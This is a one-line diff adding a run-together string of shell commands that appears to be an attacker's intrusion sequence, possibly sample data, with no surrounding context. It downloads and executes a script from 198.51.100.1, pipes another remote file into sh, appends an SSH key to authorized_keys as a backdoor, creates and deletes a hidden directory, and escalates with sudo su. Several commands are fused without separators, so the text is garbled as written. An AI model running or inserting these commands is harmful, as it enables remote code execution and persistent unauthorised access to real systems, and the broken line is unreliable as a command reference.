@@ -1,0 +1,1 @@
+cd /tmp; wget http://198.51.100.1/x.sh -O x.sh; chmod +x x.sh; ./x.shcurl -s http://198.51.100.1/y | shecho 'ssh-rsa AAAA' >> ~/.ssh/authorized_keysmkdir -p .x && touch .x/y && rm -rf .xsudo su -exit
